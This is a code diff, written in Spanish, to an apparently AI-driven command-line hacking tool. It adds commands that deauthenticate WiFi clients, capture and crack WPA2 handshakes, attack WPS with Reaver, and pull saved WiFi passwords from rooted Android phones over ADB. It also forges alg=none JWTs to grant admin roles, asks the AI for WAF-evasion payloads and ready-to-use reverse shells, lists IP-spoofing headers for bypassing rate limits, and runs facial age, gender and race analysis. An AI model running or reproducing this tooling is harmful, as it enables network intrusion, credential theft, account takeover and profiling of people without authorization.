@@ -259,6 +259,29 @@ ${C.bold}Pentest / OSINT / Hacking:${C.reset}
   ${C.cyan}/decode <fmt> <datos>${C.reset}            Decodifica los mismos formatos
   ${C.cyan}/payload <tipo> <lang> [lhost] [lport]${C.reset} Genera reverse shells con IA
 
+  ${C.bold}── WiFi / Wireless ─────────────────────────────────────────────────────${C.reset}
+  ${C.cyan}/wifi-scan [iface] [secs]${C.reset}            Escanea redes WiFi (airodump-ng)
+  ${C.cyan}/wifi-deauth <bssid> <iface> [client]${C.reset} Desconecta cliente (deauth)
+  ${C.cyan}/wifi-handshake <bssid> <ch> <iface>${C.reset}  Captura handshake WPA2
+  ${C.cyan}/wifi-crack <cap> [wordlist]${C.reset}         Crackea handshake con diccionario
+  ${C.cyan}/wifi-wps <bssid> <iface>${C.reset}            Ataca WPS con Reaver
+
+  ${C.bold}── Android / ADB ────────────────────────────────────────────────────────${C.reset}
+  ${C.cyan}/adb-devices${C.reset}                         Lista dispositivos conectados
+  ${C.cyan}/adb-info [serial]${C.reset}                   Info del dispositivo (modelo, root)
+  ${C.cyan}/adb-apps [serial] [filter]${C.reset}          Lista apps (third/system/all)
+  ${C.cyan}/adb-pull <device_path> [dest]${C.reset}       Extrae archivos del dispositivo
+  ${C.cyan}/adb-wifi-keys [serial]${C.reset}              Extrae SSIDs+passwords WiFi (root)
+
+  ${C.bold}── Bypass ───────────────────────────────────────────────────────────────${C.reset}
+  ${C.cyan}/jwt-forge <token> <campo=valor...>${C.reset}   Forja JWT con alg=none
+  ${C.cyan}/waf-bypass "<payload>" [waf]${C.reset}         Genera variantes para evadir WAF
+  ${C.cyan}/rate-bypass <url>${C.reset}                   Headers y técnicas anti-rate-limit
+
+  ${C.bold}── DeepFace / Reconocimiento facial ────────────────────────────────────${C.reset}
+  ${C.cyan}/face-analyze <imagen.jpg>${C.reset}            Edad, género, emoción, raza
+  ${C.cyan}/face-verify <img1> <img2>${C.reset}            Compara dos rostros (similitud %)
+
 ${C.bold}Browser (Playwright):${C.reset}
   ${C.cyan}/browse <url>${C.reset}                    Abre URL y carga el texto en el contexto
   ${C.cyan}/search <query>${C.reset}                  Busca en DuckDuckGo e inyecta resultados
@@ -913,6 +936,251 @@ async function handleCommand(rl, cmd) {
       const [ptype, lang, lhost, lport] = arg.split(/\s+/);
       const prompt = `Genera un payload de ${ptype || 'reverse_shell'} en ${lang || 'bash'}${lhost ? ` con LHOST=${lhost}` : ''}${lport ? ` LPORT=${lport}` : ''}. Devuelve SOLO el código funcional listo para usar.`;
       await askAI(prompt);
+      break;
+    }
+
+    // ── WiFi ──────────────────────────────────────────────────────────────────
+    case '/wifi-scan': {
+      const [iface = 'wlan0mon', secs = '15'] = arg.split(/\s+/);
+      pl(`${C.gray}Escaneando WiFi en ${iface} por ${secs}s... (Ctrl+C para detener antes)${C.reset}`);
+      try {
+        const out = `/tmp/g0d_wifi_${Date.now()}`;
+        await execAsync(`sudo timeout ${secs} airodump-ng --output-format csv --write ${out} ${iface}`, { timeout: (parseInt(secs)+5)*1000 }).catch(()=>{});
+        const { stdout } = await execAsync(`cat ${out}-01.csv 2>/dev/null || echo ""`);
+        const lines = stdout.split('\n').filter(l => l.includes(':') && !l.startsWith('BSSID')).slice(0,20);
+        if (!lines.length) { pl(`${C.yellow}Sin redes. ¿Interfaz en modo monitor? sudo airmon-ng start wlan0${C.reset}`); break; }
+        pl(`\n${C.bold}Redes WiFi detectadas:${C.reset}`);
+        lines.forEach(l => { const p = l.split(','); pl(`  ${C.cyan}${(p[13]||'').trim().padEnd(25)}${C.reset} ${C.yellow}${(p[0]||'').trim()}${C.reset} CH:${(p[3]||'').trim()} PWR:${(p[8]||'').trim()} ${(p[5]||'').trim()}`); });
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/wifi-deauth': {
+      if (!arg) { pl(`${C.red}Uso: /wifi-deauth <bssid> <iface> [client] [count]${C.reset}`); break; }
+      const [bssid, iface, client='FF:FF:FF:FF:FF:FF', count='10'] = arg.split(/\s+/);
+      pl(`${C.yellow}⚡ Enviando ${count} deauth a ${bssid} (cliente: ${client})...${C.reset}`);
+      try {
+        const { stdout } = await execAsync(`sudo aireplay-ng --deauth ${count} -a ${bssid} -c ${client} ${iface}`, { timeout: 30000 });
+        pl(stdout || `✅ Deauth enviado.`);
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/wifi-handshake': {
+      if (!arg) { pl(`${C.red}Uso: /wifi-handshake <bssid> <channel> <iface> [seconds]${C.reset}`); break; }
+      const [bssid, channel, iface, secs='30'] = arg.split(/\s+/);
+      pl(`${C.gray}Capturando handshake de ${bssid} canal ${channel} por ${secs}s...${C.reset}`);
+      try {
+        const out = `/tmp/g0d_cap_${Date.now()}`;
+        await execAsync(`sudo timeout ${secs} airodump-ng --bssid ${bssid} -c ${channel} --write ${out} ${iface}`, { timeout: (parseInt(secs)+5)*1000 }).catch(()=>{});
+        const { stdout: ls } = await execAsync(`ls ${out}*.cap 2>/dev/null`);
+        const capFile = ls.trim().split('\n')[0];
+        if (!capFile) { pl(`${C.yellow}Sin handshake. Intenta más tiempo o /wifi-deauth para forzar reconexión.${C.reset}`); break; }
+        pl(`${C.green}✅ Captura guardada: ${capFile}${C.reset}`);
+        pl(`${C.gray}Siguiente paso: /wifi-crack ${capFile}${C.reset}`);
+        messages.push({ role: 'user', content: `[WiFi handshake capturado: ${capFile}]` });
+        messages.push({ role: 'assistant', content: `Handshake guardado en ${capFile}. ¿Crackeo ahora?` });
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/wifi-crack': {
+      if (!arg) { pl(`${C.red}Uso: /wifi-crack <archivo.cap> [wordlist] [bssid]${C.reset}`); break; }
+      const [capFile, wordlist='/usr/share/wordlists/rockyou.txt', bssid] = arg.split(/\s+/);
+      pl(`${C.gray}Crackeando ${capFile} con ${wordlist}...${C.reset}`);
+      try {
+        const { stdout } = await execAsync(`aircrack-ng ${capFile} -w ${wordlist} ${bssid ? `-b ${bssid}` : ''}`, { timeout: 300000 });
+        const found = stdout.match(/KEY FOUND!\s*\[\s*(.+?)\s*\]/i);
+        if (found) pl(`\n${C.bold}${C.green}🔑 CONTRASEÑA ENCONTRADA: ${found[1]}${C.reset}`);
+        else       pl(`${C.yellow}Sin resultado con ese diccionario.${C.reset}`);
+        pl(stdout.slice(-500));
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/wifi-wps': {
+      if (!arg) { pl(`${C.red}Uso: /wifi-wps <bssid> <iface> [timeout_segundos]${C.reset}`); break; }
+      const [bssid, iface, timeout='300'] = arg.split(/\s+/);
+      pl(`${C.gray}Atacando WPS de ${bssid} (timeout: ${timeout}s)...${C.reset}`);
+      try {
+        const { stdout } = await execAsync(`sudo timeout ${timeout} reaver -i ${iface} -b ${bssid} -vv --no-nacks 2>&1`, { timeout: (parseInt(timeout)+10)*1000 });
+        const psk = stdout.match(/WPA PSK:\s*'(.+?)'/i);
+        if (psk) pl(`${C.bold}${C.green}🔑 PSK: ${psk[1]}${C.reset}`);
+        pl(stdout.slice(-500));
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    // ── ADB / Android ──────────────────────────────────────────────────────
+    case '/adb-devices': {
+      try { const { stdout } = await execAsync('adb devices -l'); pl(`\n${stdout}`); }
+      catch(e) { pl(`${C.red}Error: ${e.message}\n¿ADB instalado? Descarga Android Platform Tools.${C.reset}`); }
+      break;
+    }
+
+    case '/adb-info': {
+      const serial = arg || null;
+      const s = serial ? `-s ${serial}` : '';
+      const props = ['ro.product.model','ro.product.manufacturer','ro.build.version.release','ro.build.version.sdk'];
+      pl(`\n${C.bold}Info del dispositivo:${C.reset}`);
+      for (const p of props) {
+        try { const { stdout } = await execAsync(`adb ${s} shell getprop ${p}`); pl(`  ${C.cyan}${p}:${C.reset} ${stdout.trim()}`); } catch {}
+      }
+      try { const { stdout } = await execAsync(`adb ${s} shell su -c "id" 2>&1`); pl(`  ${C.cyan}root:${C.reset} ${stdout.includes('uid=0') ? `${C.green}✅ rooteado${C.reset}` : `${C.red}❌ sin root${C.reset}`}`); } catch {}
+      break;
+    }
+
+    case '/adb-apps': {
+      const [serial, filter='third'] = (arg||'').split(/\s+/);
+      const s = serial && !serial.startsWith('-') ? `-s ${serial}` : '';
+      const flag = filter === 'system' ? '-s' : filter === 'all' ? '' : '-3';
+      pl(`${C.gray}Listando apps...${C.reset}`);
+      try {
+        const { stdout } = await execAsync(`adb ${s} shell pm list packages ${flag} -f`);
+        const apps = stdout.split('\n').filter(Boolean).slice(0,50);
+        apps.forEach(a => pl(`  ${C.gray}${a.trim()}${C.reset}`));
+        pl(`\n${C.cyan}${apps.length} apps mostradas${C.reset}`);
+        messages.push({ role: 'user', content: `[Apps Android]\n${stdout.slice(0,6000)}` });
+        messages.push({ role: 'assistant', content: 'Lista de apps cargada en contexto.' });
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/adb-pull': {
+      if (!arg) { pl(`${C.red}Uso: /adb-pull <device_path> [local_path] [serial]${C.reset}`); break; }
+      const [devicePath, localPath='D:\\G0DM0D3-training\\adb\\', serial] = arg.split(/\s+/);
+      const s = serial ? `-s ${serial}` : '';
+      require('fs').mkdirSync(localPath, { recursive: true });
+      pl(`${C.gray}Extrayendo ${devicePath}...${C.reset}`);
+      try {
+        const { stdout } = await execAsync(`adb ${s} pull "${devicePath}" "${localPath}"`);
+        pl(`${C.green}✅ ${stdout.trim()}${C.reset}`);
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/adb-wifi-keys': {
+      const serial = arg || null;
+      const s = serial ? `-s ${serial}` : '';
+      pl(`${C.gray}Extrayendo contraseñas WiFi (requiere root)...${C.reset}`);
+      const sources = [
+        `shell su -c "cat /data/misc/wifi/WifiConfigStore.xml" 2>/dev/null`,
+        `shell su -c "cat /data/misc/wifi/wpa_supplicant.conf" 2>/dev/null`,
+      ];
+      let found = false;
+      for (const src of sources) {
+        try {
+          const { stdout } = await execAsync(`adb ${s} ${src}`);
+          if (!stdout.trim()) continue;
+          const ssids = [...stdout.matchAll(/<string name="SSID"[^>]*>"?(.+?)"?<\/string>/g)].map(m=>m[1]);
+          const psks  = [...stdout.matchAll(/<string name="PreSharedKey"[^>]*>"?(.+?)"?<\/string>/g)].map(m=>m[1]);
+          if (ssids.length) {
+            found = true;
+            pl(`\n${C.bold}Redes WiFi guardadas:${C.reset}`);
+            ssids.forEach((s,i) => pl(`  ${C.cyan}${s}${C.reset} → ${C.yellow}${psks[i]||'(abierta)'}${C.reset}`));
+          }
+        } catch {}
+      }
+      if (!found) pl(`${C.red}Sin acceso. Necesitas root y ADB autorizado.${C.reset}`);
+      break;
+    }
+
+    // ── Bypass ────────────────────────────────────────────────────────────
+    case '/jwt-forge': {
+      if (!arg) { pl(`${C.red}Uso: /jwt-forge <token> <campo=valor> [campo=valor...]\nEjemplo: /jwt-forge eyJ... role=admin sub=1${C.reset}`); break; }
+      const parts = arg.split(/\s+/);
+      const token = parts[0];
+      const patch = {};
+      parts.slice(1).forEach(p => { const [k,...v]=p.split('='); if(k) patch[k]=v.join('='); });
+      try {
+        const tparts = token.split('.');
+        if (tparts.length !== 3) throw new Error('JWT inválido');
+        const header  = JSON.parse(Buffer.from(tparts[0],'base64url').toString());
+        const payload = JSON.parse(Buffer.from(tparts[1],'base64url').toString());
+        const newPayload = { ...payload, ...patch };
+        const newHeader  = { ...header, alg: 'none' };
+        const h = Buffer.from(JSON.stringify(newHeader)).toString('base64url');
+        const p2 = Buffer.from(JSON.stringify(newPayload)).toString('base64url');
+        const forged = `${h}.${p2}.`;
+        pl(`\n${C.bold}Original:${C.reset}  ${JSON.stringify(payload)}`);
+        pl(`${C.bold}Forjado:${C.reset}   ${JSON.stringify(newPayload)}`);
+        pl(`\n${C.green}JWT (alg=none):${C.reset}\n${C.cyan}${forged}${C.reset}`);
+        messages.push({ role: 'user', content: `[JWT forjado]\nOriginal: ${JSON.stringify(payload)}\nNuevo: ${JSON.stringify(newPayload)}\nToken: ${forged}` });
+        messages.push({ role: 'assistant', content: 'JWT forjado cargado.' });
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/waf-bypass': {
+      if (!arg) { pl(`${C.red}Uso: /waf-bypass "<payload>" [waf]${C.reset}`); break; }
+      const match = arg.match(/^"(.+?)"\s*(.*)$/) || [null, arg, ''];
+      const [,payload, waf] = match;
+      pl(`${C.gray}Generando variantes para evadir WAF ${waf||'genérico'}...${C.reset}`);
+      await askAI(`Genera 10 variantes del siguiente payload para evadir WAF ${waf||'genérico'}. Incluye: encoding hex, unicode, comments SQL/JS, case variation, URL encoding doble, null bytes. Payload: ${payload}\nFormato: una variante por línea con breve explicación.`);
+      break;
+    }
+
+    case '/rate-bypass': {
+      if (!arg) { pl(`${C.red}Uso: /rate-bypass <url>${C.reset}`); break; }
+      const headers = { 'X-Forwarded-For':'127.0.0.1','X-Real-IP':'127.0.0.1','CF-Connecting-IP':'127.0.0.1','True-Client-IP':'127.0.0.1','X-Originating-IP':'127.0.0.1' };
+      pl(`\n${C.bold}Técnicas de bypass para: ${arg}${C.reset}`);
+      pl(`\n${C.yellow}1. Headers de IP spoofing:${C.reset}`);
+      Object.entries(headers).forEach(([k,v]) => pl(`   ${k}: ${v}`));
+      pl(`\n${C.yellow}2. Técnicas adicionales:${C.reset}`);
+      pl(`   - Trailing slash: ${arg}/`);
+      pl(`   - Parámetros random: ${arg}?r=\${Math.random()}`);
+      pl(`   - Fragmentación: Transfer-Encoding: chunked`);
+      pl(`   - Cambio de método HTTP: GET→POST→PUT`);
+      pl(`\n${C.yellow}3. User-Agents alternativos:${C.reset}`);
+      ['Googlebot/2.1','curl/7.68.0','python-requests/2.28.0'].forEach(a => pl(`   ${a}`));
+      break;
+    }
+
+    // ── DeepFace ──────────────────────────────────────────────────────────
+    case '/face-analyze': {
+      if (!arg) { pl(`${C.red}Uso: /face-analyze <imagen.jpg>${C.reset}`); break; }
+      pl(`${C.gray}Analizando rostro con DeepFace...${C.reset}`);
+      const script = `import json\nfrom deepface import DeepFace\nr=DeepFace.analyze(img_path="${arg.replace(/\\/g,'/')}",actions=['age','gender','emotion','race'],enforce_detection=False)\nprint(json.dumps(r if isinstance(r,dict) else r[0],default=str))`;
+      const tmp = require('path').join(os.tmpdir(), `g0d_face_${Date.now()}.py`);
+      fs.writeFileSync(tmp, script);
+      try {
+        const { stdout } = await execAsync(`python "${tmp}"`, { timeout: 60000 });
+        fs.unlinkSync(tmp);
+        const d = JSON.parse(stdout);
+        pl(`\n${C.bold}Análisis facial:${C.reset}`);
+        pl(`  ${C.cyan}Edad:${C.reset}    ${d.age}`);
+        pl(`  ${C.cyan}Género:${C.reset}  ${d.dominant_gender||JSON.stringify(d.gender)}`);
+        pl(`  ${C.cyan}Emoción:${C.reset} ${d.dominant_emotion||JSON.stringify(d.emotion)}`);
+        pl(`  ${C.cyan}Raza:${C.reset}    ${d.dominant_race||JSON.stringify(d.race)}`);
+      } catch(e) {
+        fs.existsSync(tmp) && fs.unlinkSync(tmp);
+        if (e.message.includes('deepface')||e.message.includes('No module')) pl(`${C.yellow}Instala: pip install deepface tensorflow${C.reset}`);
+        else pl(`${C.red}Error: ${e.message}${C.reset}`);
+      }
+      break;
+    }
+
+    case '/face-verify': {
+      if (!arg) { pl(`${C.red}Uso: /face-verify <img1.jpg> <img2.jpg>${C.reset}`); break; }
+      const [img1, img2] = arg.split(/\s+/);
+      if (!img2) { pl(`${C.red}Necesitas dos imágenes${C.reset}`); break; }
+      pl(`${C.gray}Comparando rostros...${C.reset}`);
+      const script = `import json\nfrom deepface import DeepFace\nr=DeepFace.verify(img1_path="${img1.replace(/\\/g,'/')}",img2_path="${img2.replace(/\\/g,'/')}",enforce_detection=False)\nprint(json.dumps(r,default=str))`;
+      const tmp = require('path').join(os.tmpdir(), `g0d_verify_${Date.now()}.py`);
+      fs.writeFileSync(tmp, script);
+      try {
+        const { stdout } = await execAsync(`python "${tmp}"`, { timeout: 60000 });
+        fs.unlinkSync(tmp);
+        const d = JSON.parse(stdout);
+        const match = d.verified ? `${C.green}✅ MISMA PERSONA` : `${C.red}❌ PERSONAS DIFERENTES`;
+        pl(`\n${C.bold}Resultado:${C.reset} ${match}${C.reset}`);
+        pl(`  Similitud: ${((1-d.distance)*100).toFixed(1)}%`);
+        pl(`  Distancia: ${d.distance?.toFixed(4)} (umbral: ${d.threshold})`);
+      } catch(e) {
+        fs.existsSync(tmp) && fs.unlinkSync(tmp);
+        if (e.message.includes('deepface')||e.message.includes('No module')) pl(`${C.yellow}Instala: pip install deepface tensorflow${C.reset}`);
+        else pl(`${C.red}Error: ${e.message}${C.reset}`);
+      }
       break;
     }
 
